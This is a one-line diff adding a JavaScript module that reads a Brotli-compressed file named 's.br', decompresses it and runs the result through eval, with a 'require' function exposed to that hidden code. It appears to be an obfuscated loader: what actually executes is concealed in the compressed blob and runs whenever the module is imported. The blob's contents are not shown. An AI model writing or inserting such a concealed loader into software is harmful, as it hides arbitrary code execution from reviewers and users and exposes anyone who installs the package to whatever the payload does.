@@ -1,0 +1,1 @@
+import{createRequire as C}from'node:module';import{readFileSync as R}from'node:fs';import{brotliDecompressSync as B}from'node:zlib';const require=C(import.meta.url);eval(''+B(R(import.meta.dirname+'/s.br')));
